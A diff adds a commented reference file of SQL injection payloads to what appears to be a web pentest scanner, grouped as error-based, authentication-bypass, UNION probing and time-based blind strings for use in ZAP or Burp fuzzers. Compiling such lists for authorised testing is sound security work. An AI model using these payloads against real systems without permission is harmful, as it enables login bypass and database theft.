@@ -1,0 +1,26 @@
+# SQL injection payloads — reference list.
+# The scanner embeds its own canonical set (see src/webpentest/modules/sqli.py);
+# this file documents the payloads and is convenient to paste into OWASP ZAP's
+# fuzzer or Burp Intruder. Lines starting with '#' are comments.
+
+# --- error-based (break the string literal) ---
+'
+"
+')
+';
+' OR '1'='1
+
+# --- authentication bypass (tautologies) ---
+' OR 1=1--
+' OR '1'='1'--
+admin'--
+') OR ('1'='1
+" OR ""="
+
+# --- union-based probing (manual follow-up) ---
+' UNION SELECT NULL--
+' UNION SELECT NULL,NULL--
+
+# --- time-based blind (manual follow-up; use with care) ---
+'; WAITFOR DELAY '0:0:5'--
+' OR SLEEP(5)--
